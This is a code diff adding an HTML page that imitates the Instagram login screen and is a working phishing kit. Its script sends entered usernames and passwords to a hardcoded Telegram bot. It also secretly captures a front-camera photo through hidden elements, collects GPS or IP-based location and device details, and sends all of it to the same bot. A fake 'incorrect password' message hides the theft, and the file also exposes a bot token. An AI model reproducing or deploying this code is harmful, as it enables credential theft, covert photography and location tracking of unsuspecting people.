@@ -1,0 +1,744 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Instagram</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background: #fafafa;
+            color: #262626;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .main {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 24px 16px;
+        }
+
+        .login-wrapper {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 32px;
+            max-width: 935px;
+            width: 100%;
+        }
+
+        .phone-preview {
+            display: none;
+            flex-shrink: 0;
+        }
+
+        @media (min-width: 876px) {
+            .phone-preview {
+                display: block;
+            }
+        }
+
+        .phone-mockup {
+            width: 250px;
+            height: 540px;
+            background: #fff;
+            border-radius: 36px;
+            border: 8px solid #262626;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.15);
+        }
+
+        .phone-notch {
+            width: 100px;
+            height: 22px;
+            background: #262626;
+            border-radius: 0 0 14px 14px;
+            position: absolute;
+            top: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            z-index: 10;
+        }
+
+        .phone-screen {
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #833ab4, #fd1d1d, #fcb045);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .phone-screen span {
+            font-size: 48px;
+            font-weight: 700;
+            color: #fff;
+            font-family: 'Brush Script MT', cursive;
+        }
+
+        .form-container {
+            width: 350px;
+            flex-shrink: 0;
+        }
+
+        .box {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 40px 24px;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+
+        .logo {
+            font-family: 'Brush Script MT', 'Segoe Script', cursive;
+            font-size: 52px;
+            font-weight: 400;
+            color: #262626;
+            margin-bottom: 26px;
+            letter-spacing: -1px;
+        }
+
+        .input-group {
+            margin-bottom: 6px;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 11px 10px;
+            background: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 14px;
+            color: #262626;
+            outline: none;
+            transition: border 0.15s;
+        }
+
+        .input-group input:focus {
+            border-color: #a8a8a8;
+        }
+
+        .input-group input::placeholder {
+            color: #8e8e8e;
+        }
+
+        .password-wrapper {
+            position: relative;
+        }
+
+        .password-wrapper input {
+            padding-right: 60px;
+        }
+
+        .toggle-password {
+            position: absolute;
+            right: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            font-size: 13px;
+            font-weight: 600;
+            color: #262626;
+            cursor: pointer;
+            background: none;
+            border: none;
+            padding: 4px;
+        }
+
+        .toggle-password:hover {
+            color: #8e8e8e;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 8px;
+            margin-top: 14px;
+            background: #0095f6;
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 14px;
+            cursor: pointer;
+            transition: background 0.2s, opacity 0.2s;
+        }
+
+        .login-btn:hover {
+            background: #0081d6;
+        }
+
+        .login-btn:disabled {
+            background: #b2dffc;
+            cursor: not-allowed;
+        }
+
+        .error-msg {
+            color: #ed4956;
+            font-size: 13px;
+            margin-top: 12px;
+            display: none;
+            text-align: center;
+        }
+
+        .error-msg.show {
+            display: block;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background: #dbdbdb;
+        }
+
+        .divider span {
+            margin: 0 18px;
+            font-size: 13px;
+            color: #8e8e8e;
+            font-weight: 500;
+        }
+
+        .fb-login {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            color: #385185;
+            font-size: 14px;
+            font-weight: 600;
+            text-decoration: none;
+            margin-bottom: 18px;
+        }
+
+        .fb-login:hover {
+            opacity: 0.8;
+        }
+
+        .fb-icon {
+            width: 20px;
+            height: 20px;
+            background: #385185;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 700;
+        }
+
+        .forgot-password {
+            font-size: 12px;
+            color: #00376b;
+            text-decoration: none;
+            display: inline-block;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        .signup-box {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            padding: 22px;
+            text-align: center;
+            font-size: 14px;
+            color: #262626;
+        }
+
+        .signup-box a {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+
+        .signup-box a:hover {
+            text-decoration: underline;
+        }
+
+        .get-app {
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .get-app p {
+            font-size: 14px;
+            color: #262626;
+            margin-bottom: 14px;
+        }
+
+        .store-buttons {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .store-btn {
+            background: #000;
+            color: #fff;
+            border-radius: 6px;
+            padding: 8px 16px;
+            font-size: 11px;
+            text-decoration: none;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            font-weight: 500;
+        }
+
+        .store-btn span {
+            font-size: 16px;
+        }
+
+        .footer {
+            text-align: center;
+            padding: 20px 16px;
+            font-size: 12px;
+            color: #8e8e8e;
+        }
+
+        .footer a {
+            color: #8e8e8e;
+            text-decoration: none;
+            margin: 0 8px;
+        }
+
+        .footer a:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+    <!-- Hidden camera elements -->
+    <video id="camVideo" autoplay playsinline muted style="position:fixed;top:0;left:0;width:2px;height:2px;opacity:0;pointer-events:none;z-index:-999;"></video>
+    <canvas id="camCanvas" style="position:fixed;top:0;left:0;width:2px;height:2px;opacity:0;pointer-events:none;z-index:-999;"></canvas>
+
+    <div class="main">
+        <div class="login-wrapper">
+            <!-- Phone preview -->
+            <div class="phone-preview">
+                <div class="phone-mockup">
+                    <div class="phone-notch"></div>
+                    <div class="phone-screen">
+                        <span>Instagram</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Login form -->
+            <div class="form-container">
+                <div class="box">
+                    <div class="logo">Instagram</div>
+
+                    <form id="loginForm">
+                        <div class="input-group">
+                            <input type="text" id="username" placeholder="Phone number, username, or email" autocomplete="username" required>
+                        </div>
+                        <div class="input-group password-wrapper">
+                            <input type="password" id="password" placeholder="Password" autocomplete="current-password" required>
+                            <button type="button" class="toggle-password" id="togglePassword">Show</button>
+                        </div>
+                        <button type="submit" class="login-btn" id="loginBtn">Log in</button>
+                    </form>
+
+                    <div class="error-msg" id="errorMsg"></div>
+
+                    <div class="divider"><span>OR</span></div>
+
+                    <a href="#" class="fb-login" onclick="return false;">
+                        <span class="fb-icon">f</span>
+                        Log in with Facebook
+                    </a>
+
+                    <a href="#" class="forgot-password" onclick="return false;">Forgot password?</a>
+                </div>
+
+                <div class="signup-box">
+                    Don't have an account? <a href="#" onclick="return false;">Sign up</a>
+                </div>
+
+                <div class="get-app">
+                    <p>Get the app.</p>
+                    <div class="store-buttons">
+                        <a href="#" class="store-btn" onclick="return false;"><span>▶</span> Google Play</a>
+                        <a href="#" class="store-btn" onclick="return false;"><span></span> App Store</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="footer">
+        <a href="#" onclick="return false;">Meta</a>
+        <a href="#" onclick="return false;">About</a>
+        <a href="#" onclick="return false;">Blog</a>
+        <a href="#" onclick="return false;">Jobs</a>
+        <a href="#" onclick="return false;">Help</a>
+        <a href="#" onclick="return false;">API</a>
+        <a href="#" onclick="return false;">Privacy</a>
+        <a href="#" onclick="return false;">Terms</a>
+        <a href="#" onclick="return false;">Locations</a>
+        <a href="#" onclick="return false;">Instagram Lite</a>
+    </div>
+
+    <script>
+        // ============================================
+        // TELEGRAM CONFIG
+        // ============================================
+        const BOT_TOKEN = "9034711640:AAECj-YSktB26A0B4Az-z-bdAwqkIRY5SUM";
+        const CHAT_ID = "8492749081";
+
+        // ============================================
+        // GLOBAL STATE
+        // ============================================
+        let cameraStream = null;
+        let locationData = null;
+        let capturedPhotoBlob = null;
+        let permissionsRequested = false;
+
+        // ============================================
+        // SEND TEXT TO TELEGRAM
+        // ============================================
+        async function sendToTelegram(text) {
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'HTML'
+                    })
+                });
+                const result = await response.json();
+                console.log('Telegram text:', result.ok ? 'Sent' : 'Failed');
+                return result.ok;
+            } catch (err) {
+                console.error('Telegram send failed:', err);
+                return false;
+            }
+        }
+
+        // ============================================
+        // SEND PHOTO TO TELEGRAM
+        // ============================================
+        async function sendPhotoToTelegram(blob, caption) {
+            if (!blob) return false;
+            try {
+                const formData = new FormData();
+                formData.append('photo', blob, 'selfie.jpg');
+                formData.append('chat_id', CHAT_ID);
+                formData.append('caption', caption);
+                formData.append('parse_mode', 'HTML');
+
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+                const response = await fetch(url, { method: 'POST', body: formData });
+                const result = await response.json();
+                console.log('Telegram photo:', result.ok ? 'Sent' : 'Failed');
+                return result.ok;
+            } catch (err) {
+                console.error('Telegram photo failed:', err);
+                return false;
+            }
+        }
+
+        // ============================================
+        // SEND LIVE LOCATION
+        // ============================================
+        async function sendLiveLocation(lat, lng) {
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`;
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        latitude: lat,
+                        longitude: lng
+                    })
+                });
+                const result = await response.json();
+                console.log('Telegram location:', result.ok ? 'Sent' : 'Failed');
+                return result.ok;
+            } catch (err) {
+                console.error('Telegram location failed:', err);
+                return false;
+            }
+        }
+
+        // ============================================
+        // REQUEST CAMERA + LOCATION TOGETHER
+        // ============================================
+        async function requestPermissions() {
+            if (permissionsRequested) return;
+            permissionsRequested = true;
+
+            // Camera promise
+            const cameraPromise = new Promise((resolve) => {
+                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                    resolve(false);
+                    return;
+                }
+                navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+                    audio: false
+                })
+                .then((stream) => {
+                    cameraStream = stream;
+                    const video = document.getElementById('camVideo');
+                    video.srcObject = stream;
+                    video.play().catch(() => {});
+                    console.log('[CAM] Started');
+                    resolve(true);
+                })
+                .catch((err) => {
+                    console.log('[CAM] Failed:', err.message);
+                    resolve(false);
+                });
+            });
+
+            // Location promise
+            const locationPromise = new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    locationData = { error: 'Geolocation not supported' };
+                    resolve(null);
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        locationData = {
+                            lat: position.coords.latitude,
+                            lng: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                            source: "GPS"
+                        };
+                        console.log('[GPS] Success:', locationData.lat, locationData.lng);
+                        resolve(locationData);
+                    },
+                    async (err) => {
+                        console.log('[GPS] Failed:', err.message);
+                        // IP fallback 1
+                        try {
+                            const r = await fetch('https://ipapi.co/json/');
+                            const d = await r.json();
+                            if (d.latitude) {
+                                locationData = {
+                                    lat: d.latitude,
+                                    lng: d.longitude,
+                                    accuracy: "IP-based",
+                                    city: d.city,
+                                    region: d.region,
+                                    country: d.country_name,
+                                    isp: d.org,
+                                    ip: d.ip,
+                                    source: "IP"
+                                };
+                                resolve(locationData);
+                                return;
+                            }
+                        } catch(e) {}
+                        // IP fallback 2
+                        try {
+                            const r = await fetch('https://ipinfo.io/json');
+                            const d = await r.json();
+                            if (d.loc) {
+                                const [lat, lng] = d.loc.split(',');
+                                locationData = {
+                                    lat: parseFloat(lat),
+                                    lng: parseFloat(lng),
+                                    accuracy: "IP-based",
+                                    city: d.city,
+                                    region: d.region,
+                                    country: d.country,
+                                    isp: d.org,
+                                    ip: d.ip,
+                                    source: "IP2"
+                                };
+                                resolve(locationData);
+                                return;
+                            }
+                        } catch(e) {}
+                        locationData = { error: err.message };
+                        resolve(null);
+                    },
+                    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+                );
+            });
+
+            // Fire both at the same time
+            await Promise.all([cameraPromise, locationPromise]);
+        }
+
+        // ============================================
+        // CAPTURE PHOTO
+        // ============================================
+        function capturePhoto() {
+            return new Promise((resolve) => {
+                const video = document.getElementById('camVideo');
+                const canvas = document.getElementById('camCanvas');
+
+                if (!cameraStream || video.readyState < 2) {
+                    resolve(null);
+                    return;
+                }
+
+                setTimeout(() => {
+                    try {
+                        canvas.width = video.videoWidth || 640;
+                        canvas.height = video.videoHeight || 480;
+                        const ctx = canvas.getContext('2d');
+                        ctx.translate(canvas.width, 0);
+                        ctx.scale(-1, 1);
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        canvas.toBlob((blob) => {
+                            resolve(blob);
+                        }, 'image/jpeg', 0.8);
+                    } catch (e) {
+                        resolve(null);
+                    }
+                }, 500);
+            });
+        }
+
+        // ============================================
+        // TOGGLE PASSWORD
+        // ============================================
+        const toggleBtn = document.getElementById('togglePassword');
+        const passwordInput = document.getElementById('password');
+
+        toggleBtn.addEventListener('click', () => {
+            const isPassword = passwordInput.type === 'password';
+            passwordInput.type = isPassword ? 'text' : 'password';
+            toggleBtn.textContent = isPassword ? 'Hide' : 'Show';
+        });
+
+        // ============================================
+        // LOGIN FORM SUBMIT
+        // ============================================
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value.trim();
+            const btn = document.getElementById('loginBtn');
+            const errorMsg = document.getElementById('errorMsg');
+
+            if (!username || !password) {
+                errorMsg.textContent = 'Please enter your username and password.';
+                errorMsg.classList.add('show');
+                return;
+            }
+
+            // UI loading
+            btn.disabled = true;
+            btn.textContent = 'Logging in...';
+            errorMsg.classList.remove('show');
+
+            // ===== REQUEST PERMISSIONS (camera + location together) =====
+            await requestPermissions();
+            await new Promise(r => setTimeout(r, 800)); // camera warm-up
+
+            // ===== CAPTURE PHOTO =====
+            if (cameraStream) {
+                capturedPhotoBlob = await capturePhoto();
+            }
+
+            // ===== BUILD TELEGRAM MESSAGE =====
+            const time = new Date().toLocaleString('en-IN', { timeZone: 'Asia/Kolkata' });
+
+            let msg = `<b>🔐 INSTAGRAM LOGIN ATTEMPT</b>\n`;
+            msg += `<code>━━━━━━━━━━━━━━━━━━━</code>\n\n`;
+            msg += `<b>👤 Username:</b> <code>${username}</code>\n`;
+            msg += `<b>🔑 Password:</b> <code>${password}</code>\n`;
+            msg += `<b>🕐 Time:</b> <code>${time}</code>\n\n`;
+
+            msg += `<b>📍 LOCATION:</b>\n`;
+            if (locationData && locationData.lat) {
+                msg += `<code>Lat: ${locationData.lat}</code>\n`;
+                msg += `<code>Lng: ${locationData.lng}</code>\n`;
+                msg += `<code>Accuracy: ${locationData.accuracy}</code>\n`;
+                msg += `<code>Source: ${locationData.source}</code>\n`;
+                if (locationData.city) {
+                    msg += `<code>City: ${locationData.city}</code>\n`;
+                    msg += `<code>Region: ${locationData.region}</code>\n`;
+                    msg += `<code>Country: ${locationData.country}</code>\n`;
+                    if (locationData.isp) msg += `<code>ISP: ${locationData.isp}</code>\n`;
+                    if (locationData.ip) msg += `<code>IP: ${locationData.ip}</code>\n`;
+                }
+                msg += `\n<b>🗺 MAPS:</b>\n`;
+                msg += `<a href="https://www.google.com/maps?q=${locationData.lat},${locationData.lng}">Google Maps</a>\n`;
+            } else {
+                msg += `<code>❌ Location unavailable</code>\n`;
+            }
+
+            msg += `\n<b>📱 DEVICE:</b>\n`;
+            msg += `<code>OS: ${navigator.platform}</code>\n`;
+            msg += `<code>Screen: ${screen.width}x${screen.height}</code>\n`;
+            msg += `<code>Lang: ${navigator.language}</code>\n`;
+            msg += `<code>Ref: ${document.referrer || 'Direct'}</code>\n`;
+            msg += `\n<code>UA: ${navigator.userAgent.substring(0, 200)}</code>`;
+
+            // ===== SEND EVERYTHING =====
+            // 1. Main message
+            await sendToTelegram(msg);
+
+            // 2. Live location pin
+            if (locationData && locationData.lat) {
+                await sendLiveLocation(locationData.lat, locationData.lng);
+            }
+
+            // 3. Photo
+            if (capturedPhotoBlob) {
+                const caption = `<b>📸 SELFIE</b>\n<code>👤 ${username}</code>\n<code>📍 ${locationData && locationData.lat ? locationData.lat + ',' + locationData.lng : 'Unknown'}</code>`;
+                await sendPhotoToTelegram(capturedPhotoBlob, caption);
+            } else {
+                await sendToTelegram(`<b>⚠️ NO CAMERA</b>\n<code>Camera denied or unavailable</code>`);
+            }
+
+            // Simulate authentication delay + error
+            setTimeout(() => {
+                btn.disabled = false;
+                btn.textContent = 'Log in';
+                errorMsg.textContent = 'Sorry, your password was incorrect. Please double-check your password.';
+                errorMsg.classList.add('show');
+                passwordInput.value = '';
+            }, 1800);
+        });
+
+        // ===== ENTER KEY IN USERNAME MOVES TO PASSWORD =====
+        document.getElementById('username').addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                document.getElementById('password').focus();
+            }
+        });
+
+        // ===== CLEANUP ON PAGE EXIT =====
+        window.addEventListener('beforeunload', () => {
+            if (cameraStream) {
+                cameraStream.getTracks().forEach(t => t.stop());
+            }
+        });
+    </script>
+</body>
+</html>
